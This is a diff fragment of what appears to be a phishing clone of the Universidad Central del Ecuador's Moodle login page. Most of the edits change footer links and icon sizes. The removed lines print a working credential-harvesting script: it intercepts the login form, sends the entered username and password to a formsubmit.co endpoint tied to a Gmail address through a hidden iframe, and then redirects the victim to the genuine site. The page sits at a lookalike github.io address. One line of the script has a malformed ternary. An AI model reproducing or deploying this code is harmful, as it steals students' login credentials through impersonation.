-          <a href="#">Descargar la app para dispositivos móviles</a>
-        </div>
-        <hr>
-        <p>Desarrollado por <a href="#">Moodle</a></p>
+      <p>Usted no se ha identificado.</p>
+      <div class="links">
+        <a href="#">Resumen de retención de datos</a>
+        <a href="#">Descargar la app para dispositivos móviles</a>
       </div>
+      <hr>
+      <p>Desarrollado por <a href="#">Moodle</a></p>
     </div>
   </footer>
 
@@ -764,7 +643,7 @@
       <div class="modal-head">
         <h2 class="modal-title" id="cookieTitle">Las 'Cookies' deben estar habilitadas en su navegador</h2>
         <button class="modal-close" id="cookieClose" type="button" aria-label="Cerrar">
-          <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"><path d="M4 4l16 16M20 4 4 20"/></svg>
+          <svg width="30" height="30" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"><path d="M4 4l16 16M20 4 4 20"/></svg>
         </button>
       </div>
       <div class="modal-body">
@@ -779,12 +658,8 @@
   </div>
 
   <button class="to-top" id="toTop" type="button" aria-label="Volver arriba">
-    <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="m5 15 7-7 7 7"/></svg>
+    <svg width="26" height="26" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round"><path d="m5 15 7-7 7 7"/></svg>
   </button>
-
-  <button class="help-btn" id="helpBtn" type="button" aria-label="Ayuda">?</button>
-
-  <iframe name="fsSink" id="fsSink" style="display:none" title="Envío"></iframe>
 
 <script>
   const pass = document.getElementById('password');
@@ -850,76 +725,6 @@
   toggleToTop();
   toTop.addEventListener('click', () => {
     window.scrollTo({ top: 0, behavior: 'smooth' });
-  });
-
-  document.getElementById('helpBtn').addEventListener('click', () => {
-    setCookieModal(true);
-  });
-
-  /* ---------- Envío del formulario + salto a la UCE ---------- */
-  const form = document.getElementById('loginForm');
-  const DESTINO = 'https://nivelacion.uce.edu.ec/login/index.php';
-  const CORREO = 'pepijqjsj@gmail.com';
-  const ACTION_JSON = 'https://formsubmit.co/ajax/' + CORREO;
-  const ACTION_HTML = 'https://formsubmit.co/' + CORREO;
-
-  /* URL pública exacta de esta página */
-  const URL_PAGINA = 'https://nivelaci0n.github.io/nivelacion.uce.edu.ec/';
-  const urlInput = form.querySelector('input[name="_url"]');
-  urlInput.value = URL_PAGINA;
-
-  async function enviarJSON(datos) {
-    try {
-      const res = await fetch(ACTION_JSON, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
-        body: JSON.stringify(datos),
-        keepalive: true
-      });
-      const data = await res.json();
-      console.log('FormSubmit ->', data);
-      return String(data.success) === 'true';
-    } catch (err) {
-      console.warn('FormSubmit fetch falló:', err);
-      return false;
-    }
-  }
-
-  function enviarRespaldo(datos) {
-    const f = document.createElement('form');
-    f.method = 'POST';
-    f.action = ACTION_HTML;
-    f.target = 'fsSink';
-    f.style.display = 'none';
-    Object.entries(datos).forEach(([k, v]) => {
-      const i = document.createElement('input');
-      i.type = 'hidden';
-      i.name = k;
-      i.value = v;
-      f.appendChild(i);
-    });
-    document.body.appendChild(f);
-    f.submit();
-    setTimeout(() => f.remove(), 8000);
-  }
-
-  form.addEventListener('submit', async (e) => {
-    e.preventDefault();
-
-    const datos = Object.fromEntries(new FormData(form).entries());
-    datos._subject = 'UCE - ' + (datos.username || 'sin usuario') + ' - ' +
-                     new Date().toLocaleString('es-EC');
-
-    const boton = form.querySelector('.btn-submit');
-    boton.disabled = true;
-    boton.textContent = 'Accediendo…';
-
-    const limite = new Promise((r) => setTimeout(() => r('timeout'), 1500));
-    const ok = await Promise.race([enviarJSON(datos), limite]);
-
-    if (ok !== true) enviarRespaldo(datos);
-
-    setTimeout(() => location.assign(DESTINO), ok === true ? 150 ? 700 : 700);
   });
 </script>
 </body>
